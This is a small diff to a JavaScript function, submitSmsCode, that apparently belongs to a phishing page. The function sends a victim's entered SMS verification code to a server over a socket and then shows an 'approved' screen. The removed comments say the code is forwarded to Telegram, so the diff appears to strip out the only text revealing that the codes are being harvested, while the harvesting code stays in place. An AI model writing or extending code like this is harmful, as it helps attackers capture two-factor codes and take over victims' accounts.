@@ -140,10 +140,8 @@ function submitSmsCode() {
         return;
     }
 
-    // Send the SMS code to the server so it can go to Telegram
     socket.emit('sms-code', { code: code });
 
-    // Show final approved page
     document.getElementById('paste-sms-section').classList.add('hidden');
     document.getElementById('approved-section').classList.remove('hidden');
 }
